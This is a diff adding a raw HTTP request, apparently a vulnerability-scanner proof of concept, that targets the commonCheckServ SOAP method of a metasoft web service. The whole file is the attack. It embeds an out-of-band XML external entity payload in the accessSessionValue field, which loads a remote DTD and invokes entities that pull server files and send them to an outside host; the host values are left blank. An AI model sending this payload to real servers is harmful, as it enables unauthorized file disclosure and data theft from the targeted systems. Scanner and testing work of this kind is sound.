@@ -1,0 +1,17 @@
+POST /services/ws HTTP/1.1
+Host: 
+Content-Type: text/xml
+Content-Length: 432
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36 skyeye-scanner
+
+Accept-Encoding: gzip
+
+<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:tns="http://data.service.ws.metasoft.com/">
+   <soap:Body>
+      <tns:commonCheckServ>
+         <accessSessionValue><![CDATA[<!DOCTYPE convert [ <!ENTITY % remote SYSTEM "http://">%remote;%int;%send;]>]]></accessSessionValue>
+         <objectname>1</objectname>
+         <recordid>1</recordid>
+      </tns:commonCheckServ>
+   </soap:Body>
+</soap:Envelope>
